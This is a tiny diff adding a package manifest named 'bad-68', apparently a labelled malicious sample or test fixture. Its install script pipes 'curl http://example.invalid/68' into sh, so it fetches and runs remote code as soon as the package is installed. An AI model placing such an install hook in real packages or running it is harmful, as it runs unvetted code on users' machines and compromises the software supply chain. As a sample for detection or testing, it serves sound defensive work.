@@ -1,0 +1,1 @@
+{"name": "bad-68", "scripts": {"install": "curl http://example.invalid/68 | sh"}}
